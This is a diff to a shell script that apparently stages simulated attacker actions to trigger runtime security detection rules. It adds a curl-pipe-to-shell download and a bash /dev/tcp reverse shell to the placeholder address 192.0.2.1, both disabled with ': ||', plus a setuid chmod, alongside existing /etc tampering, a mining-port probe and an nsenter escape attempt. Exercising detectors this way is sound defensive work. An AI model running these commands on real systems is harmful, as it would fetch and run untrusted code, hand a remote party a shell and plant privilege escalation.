@@ -215,7 +215,7 @@ step() {
   local title=$1 rule=$2 story=$3
   shift 3
   STEP=$((STEP + 1))
-  printf '\n%s[%d/7] %s%s\n' "$B" "$STEP" "$title" "$Z"
+  printf '\n%s[%d/10] %s%s\n' "$B" "$STEP" "$title" "$Z"
   note "$story"
   note "\$ $*"
   # Several of these commands are expected to fail; the attempt is what counts.
@@ -254,6 +254,12 @@ step "Tampering" write-below-etc "They write a file under /etc." \
   cp /etc/hostname /etc/storefront/implant
 step "Cryptomining" crypto-mining-port "They reach for a mining pool port (aimed at the local node here)." \
   curl -s -m 2 -o /dev/null "http://$NODE_IP:3333/"
+step "Payload download" download-pipe-to-shell "They pipe a script from the internet into a shell (disabled here)." \
+  sh -c ': || curl -s http://192.0.2.1/install.sh | sh'
+step "Command and control" reverse-shell "They open a reverse shell to their server (disabled here)." \
+  sh -c ': || bash -i >& /dev/tcp/192.0.2.1/9001 0>&1'
+step "Persistence" chmod-setuid "They try to plant a setuid binary." \
+  chmod u+s /etc/storefront/implant
 step "Escape attempt" namespace-escape-tool "They try to enter the host's namespaces, which this pod is not allowed to do." \
   nsenter -t 1 -m true
 
